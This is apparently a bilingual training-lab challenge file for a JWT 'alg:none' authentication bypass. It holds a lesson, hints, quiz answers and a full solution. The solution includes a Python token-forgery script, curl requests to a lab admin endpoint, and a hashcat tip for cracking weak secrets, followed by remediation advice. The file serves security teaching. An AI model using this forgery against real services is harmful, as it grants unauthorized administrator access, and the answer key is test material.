@@ -1,0 +1,238 @@
+id: w08-jwt
+path: web
+area: web
+level: difficile
+score: 7
+order: 8
+tags: [jwt, authentication, alg-none, broken-auth]
+guides: [web-recon, metodo, report]
+cwes: [347]
+title: {it: "W08 · JWT: autenticazione rotta (alg:none)", en: "W08 · JWT: broken authentication (alg:none)"}
+summary:
+  it: "Un portale rilascia token JWT (HS256) al login. Il verificatore si fida dell'algoritmo scritto nell'header: forgia un token con alg:none e firma vuota, diventa amministratore e leggi la flag."
+  en: "A portal issues JWT (HS256) on login. The verifier trusts the algorithm written in the header: forge a token with alg:none and an empty signature, become administrator and read the flag."
+lesson:
+  it: |
+    ## Che cos'è un JWT
+    Un *JSON Web Token* è una stringa in tre parti separate da punti:
+    `header.payload.signature`. Ogni parte è codificata in **base64url** (non è cifratura: chiunque la può
+    decodificare).
+    - **header**: un JSON con i metadati, fra cui l'algoritmo di firma `alg` (es. `HS256`);
+    - **payload**: un JSON con le *claim* (chi sei, che ruolo hai, scadenza…);
+    - **signature**: la firma che lega header e payload a una chiave segreta.
+
+    ## La firma e perché conta
+    Con `HS256` la firma è un **HMAC-SHA256** calcolato su `header.payload` usando un **segreto condiviso**.
+    Al login il server firma il token; a ogni richiesta ricalcola la firma con la *propria* chiave e la
+    confronta. Se combacia, le claim sono autentiche; se no, il token va rifiutato. È **questo** controllo
+    che impedisce a un utente di modificarsi il ruolo.
+
+    ## Il difetto: fidarsi dell'header (CWE-347)
+    Un verificatore scritto male decide **come** verificare in base a ciò che dice il token stesso:
+    - **alg:none** — lo standard prevede un algoritmo "nessuno" per i token non firmati. Se il verificatore
+      lo accetta, un attaccante mette `{"alg":"none"}` nell'header, lascia la **firma vuota** e il server
+      non controlla nulla: può scrivere qualsiasi claim, ad esempio `"role":"admin"`.
+    - **segreto debole** — se la chiave HMAC è banale (`secret`, `changeme`), un token catturato si
+      **cracca** offline e si **rifirma** con le claim desiderate.
+
+    ## Come si cerca
+    - decodifica le **tre parti** base64url del token e leggi header e payload;
+    - guarda il campo `alg` e prova a metterlo a `none` con firma vuota;
+    - prova segreti deboli per rifirmare il token;
+    - cambia una claim sensibile (`role`, `user`) e vedi se il server se ne accorge.
+  en: |
+    ## What a JWT is
+    A *JSON Web Token* is a string in three dot-separated parts: `header.payload.signature`. Each part is
+    **base64url**-encoded (this is not encryption: anyone can decode it).
+    - **header**: a JSON with metadata, including the signature algorithm `alg` (e.g. `HS256`);
+    - **payload**: a JSON with the *claims* (who you are, your role, expiry…);
+    - **signature**: the signature binding header and payload to a secret key.
+
+    ## The signature and why it matters
+    With `HS256` the signature is an **HMAC-SHA256** computed over `header.payload` using a **shared
+    secret**. On login the server signs the token; on every request it recomputes the signature with *its
+    own* key and compares. If they match the claims are authentic; if not, the token must be rejected. It is
+    **this** check that stops a user from changing their own role.
+
+    ## The flaw: trusting the header (CWE-347)
+    A badly written verifier decides **how** to verify based on what the token itself says:
+    - **alg:none** — the standard defines a "none" algorithm for unsigned tokens. If the verifier accepts
+      it, an attacker puts `{"alg":"none"}` in the header, leaves the **signature empty**, and the server
+      checks nothing: it can set any claim, e.g. `"role":"admin"`.
+    - **weak secret** — if the HMAC key is trivial (`secret`, `changeme`), a captured token can be
+      **cracked** offline and **re-signed** with the desired claims.
+
+    ## How to look
+    - decode the **three** base64url parts of the token and read header and payload;
+    - look at the `alg` field and try setting it to `none` with an empty signature;
+    - try weak secrets to re-sign the token;
+    - change a sensitive claim (`role`, `user`) and see whether the server notices.
+briefing:
+  it: |
+    Il **Portale Aziendale** di Delta Servizi è su **http://10.66.28.10/**. Al login rilascia un **token
+    JWT** (HS256) che poi presenti nelle chiamate successive. Ti è stato dato un account normale di prova:
+
+    - utente **mrossi** · password **password123**
+
+    Il token si presenta in `Authorization: Bearer <token>` oppure nel cookie `token`.
+
+    Obiettivi:
+    1. accedi con l'account e osserva il tuo token: con `GET /api/me` vedi le sue claim, ma `GET /admin` ti
+       **nega** l'accesso (il tuo ruolo è `user`, non `admin`);
+    2. **forgia** un token da amministratore sfruttando il difetto del verificatore, raggiungi `/admin` e
+       recupera la **flag** (flag `admin`);
+    3. indica di quale **classe di vulnerabilità** si tratta e **cosa** nell'header disattiva il controllo
+       della firma.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    Delta Servizi's **Company Portal** is at **http://10.66.28.10/**. On login it issues a **JWT** (HS256)
+    that you then present on later calls. You were given an ordinary test account:
+
+    - user **mrossi** · password **password123**
+
+    The token is presented in `Authorization: Bearer <token>` or in the `token` cookie.
+
+    Goals:
+    1. log in and look at your token: `GET /api/me` shows its claims, but `GET /admin` **denies** you (your
+       role is `user`, not `admin`);
+    2. **forge** an administrator token by abusing the verifier's flaw, reach `/admin` and recover the
+       **flag** (flag `admin`);
+    3. state which **vulnerability class** this is and **what** in the header disables the signature check.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.28.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: portale, ips: {lan: 10.66.28.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: admin, title: {it: "Accesso admin via JWT forgiato (alg:none)", en: "Admin access via forged JWT (alg:none)"}, points: 60, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: formato, points: 5, prompt: {it: "In che formato è il token rilasciato al login? (sigla)", en: "What format is the token issued at login? (acronym)"}, answers: ["jwt", "json web token", "re:jwt"]}
+  - {id: header, points: 5, prompt: {it: "Quale valore dell'header `alg` fa sì che il server NON controlli la firma?", en: "Which value of the header `alg` makes the server NOT check the signature?"}, answers: ["none", "alg:none", "re:none"]}
+  - {id: parte, points: 5, prompt: {it: "Quale parte del token il server non riesce a verificare, permettendo la contraffazione?", en: "Which part of the token does the server fail to verify, allowing forgery?"}, answers: ["signature", "firma", "re:signature|firma"]}
+hints:
+  - {cost: 2, text: {it: "Dopo il login il server ti dà un token in tre pezzi separati da punti: `header.payload.signature`. Ogni pezzo è base64url. Decodificali e guarda cosa contengono header e payload: `echo <pezzo> | base64 -d` (aggiungi `=` di padding se serve).", en: "After login the server gives you a token in three dot-separated pieces: `header.payload.signature`. Each piece is base64url. Decode them and look at what header and payload contain: `echo <piece> | base64 -d` (add `=` padding if needed)."}}
+  - {cost: 3, text: {it: "È l'**header** a scegliere l'algoritmo di firma (campo `alg`, es. `HS256`). Il verificatore si fida di quel campo. E se il token dichiarasse di non essere firmato affatto? Prova a impostare `alg` su `none`.", en: "It is the **header** that chooses the signature algorithm (field `alg`, e.g. `HS256`). The verifier trusts that field. What if the token declared it is not signed at all? Try setting `alg` to `none`."}}
+  - {cost: 5, text: {it: "Forgia il token a mano: header `{\"typ\":\"JWT\",\"alg\":\"none\"}`, payload `{\"user\":\"admin\",\"role\":\"admin\"}`, **firma vuota**. Il token è `base64url(header).base64url(payload).` (nota il punto finale, terzo segmento vuoto). Mandalo a `/admin` in `Authorization: Bearer <token>`.", en: "Forge the token by hand: header `{\"typ\":\"JWT\",\"alg\":\"none\"}`, payload `{\"user\":\"admin\",\"role\":\"admin\"}`, **empty signature**. The token is `base64url(header).base64url(payload).` (note the trailing dot, empty third segment). Send it to `/admin` in `Authorization: Bearer <token>`."}}
+solution:
+  it: |
+    ## 1. Login e ricognizione
+    Accedi con l'account normale e tieni il token. Da terminale, con JSON:
+    ```
+    curl -s -H 'Content-Type: application/json' \
+         -d '{"utente":"mrossi","password":"password123"}' \
+         http://10.66.28.10/login
+    ```
+    La risposta contiene `"token":"eyJ...eyJ...firma"`. Presentandolo a `/api/me` vedi le tue claim
+    (`"role":"user"`), ma `/admin` ti nega l'accesso:
+    ```
+    T="<token-del-login>"
+    curl -s -H "Authorization: Bearer $T" http://10.66.28.10/api/me      # role=user
+    curl -s -H "Authorization: Bearer $T" http://10.66.28.10/admin       # Accesso negato
+    ```
+
+    ## 2. Analisi del token
+    Un JWT è `header.payload.signature`, ogni parte in base64url. Decodifica l'header:
+    ```
+    echo 'eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9' | base64 -d     # {"typ":"JWT","alg":"HS256"}
+    ```
+    L'header annuncia l'algoritmo `alg`. **Il verificatore si fida di quel campo**: è il difetto (CWE-347).
+
+    ## 3. Forgiatura del token con alg:none (flag `admin`)
+    Costruisci un token non firmato: header con `alg:none`, payload con `role:admin`, e **firma vuota**
+    (terzo segmento assente -> il token finisce con un punto). Nessuna chiave serve.
+    ```
+    python3 - <<'PY'
+    import base64, json
+    def b64u(raw): return base64.urlsafe_b64encode(raw).rstrip(b"=").decode()
+    header  = b64u(json.dumps({"typ":"JWT","alg":"none"}).encode())
+    payload = b64u(json.dumps({"user":"admin","role":"admin"}).encode())
+    token = header + "." + payload + "."        # <-- punto finale: firma VUOTA
+    print(token)
+    PY
+    ```
+    Presenta il token forgiato a `/admin`:
+    ```
+    FORGED="<token-forgiato>"
+    curl -s -H "Authorization: Bearer $FORGED" http://10.66.28.10/admin
+    ```
+    Il server legge `alg:none`, **salta il controllo della firma**, vede `role=admin` e restituisce
+    `ACADEMY{...}`: è la flag `admin`. (Puoi anche presentarlo come cookie: `-b "token=$FORGED"`, oppure
+    verificarlo prima con `GET /api/me`, che mostra `user=admin`.)
+
+    ## 4. Percorso secondario (segreto debole)
+    Il segreto HMAC del server è banale (`secret`). Anche senza il trucco `alg:none`, un token HS256
+    catturato si cracca offline (`hashcat -m 16500`, o una wordlist) e si **rifirma** con `role:admin`
+    mantenendo `alg:HS256`. Il risultato è lo stesso; `alg:none` è solo la via più diretta.
+
+    ## 5. Nel report
+    - **Verifica errata della firma / JWT auth rotta** (CWE-347): il server sceglie *come* verificare in
+      base a dati controllati dall'attaccante (l'header `alg`), e accetta token non firmati.
+      Rimedi:
+      - **fissare l'algoritmo lato server** e non fidarsi mai dell'`alg` del client;
+      - **rifiutare `none`** e qualunque token senza firma valida;
+      - **verificare sempre** la firma con la chiave del server;
+      - usare un **segreto forte** e casuale (o chiavi asimmetriche RS/ES con la sola chiave pubblica per
+        la verifica);
+      - usare una **libreria JWT collaudata**, configurata con l'elenco esplicito degli algoritmi ammessi.
+  en: |
+    ## 1. Login and recon
+    Log in with the normal account and keep the token. From the terminal, with JSON:
+    ```
+    curl -s -H 'Content-Type: application/json' \
+         -d '{"utente":"mrossi","password":"password123"}' \
+         http://10.66.28.10/login
+    ```
+    The response contains `"token":"eyJ...eyJ...signature"`. Presenting it to `/api/me` shows your claims
+    (`"role":"user"`), but `/admin` denies you:
+    ```
+    T="<token-from-login>"
+    curl -s -H "Authorization: Bearer $T" http://10.66.28.10/api/me      # role=user
+    curl -s -H "Authorization: Bearer $T" http://10.66.28.10/admin       # Access denied
+    ```
+
+    ## 2. Inspect the token
+    A JWT is `header.payload.signature`, each part in base64url. Decode the header:
+    ```
+    echo 'eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9' | base64 -d     # {"typ":"JWT","alg":"HS256"}
+    ```
+    The header announces the algorithm `alg`. **The verifier trusts that field**: that is the flaw (CWE-347).
+
+    ## 3. Forge the token with alg:none (flag `admin`)
+    Build an unsigned token: a header with `alg:none`, a payload with `role:admin`, and an **empty
+    signature** (third segment absent -> the token ends with a dot). No key is needed.
+    ```
+    python3 - <<'PY'
+    import base64, json
+    def b64u(raw): return base64.urlsafe_b64encode(raw).rstrip(b"=").decode()
+    header  = b64u(json.dumps({"typ":"JWT","alg":"none"}).encode())
+    payload = b64u(json.dumps({"user":"admin","role":"admin"}).encode())
+    token = header + "." + payload + "."        # <-- trailing dot: EMPTY signature
+    print(token)
+    PY
+    ```
+    Present the forged token to `/admin`:
+    ```
+    FORGED="<forged-token>"
+    curl -s -H "Authorization: Bearer $FORGED" http://10.66.28.10/admin
+    ```
+    The server reads `alg:none`, **skips the signature check**, sees `role=admin` and returns
+    `ACADEMY{...}`: the `admin` flag. (You can also present it as a cookie: `-b "token=$FORGED"`, or check
+    it first with `GET /api/me`, which shows `user=admin`.)
+
+    ## 4. Secondary path (weak secret)
+    The server's HMAC secret is trivial (`secret`). Even without the `alg:none` trick, a captured HS256
+    token can be cracked offline (`hashcat -m 16500`, or a wordlist) and **re-signed** with `role:admin`
+    keeping `alg:HS256`. The result is the same; `alg:none` is just the most direct route.
+
+    ## 5. In the report
+    - **Improper signature verification / broken JWT auth** (CWE-347): the server chooses *how* to verify
+      based on attacker-controlled data (the `alg` header), and accepts unsigned tokens.
+      Fixes:
+      - **pin the algorithm server-side** and never trust the client's `alg`;
+      - **reject `none`** and any token without a valid signature;
+      - **always verify** the signature with the server's key;
+      - use a **strong, random secret** (or asymmetric RS/ES keys, with only the public key for
+        verification);
+      - use a **vetted JWT library**, configured with an explicit list of accepted algorithms.
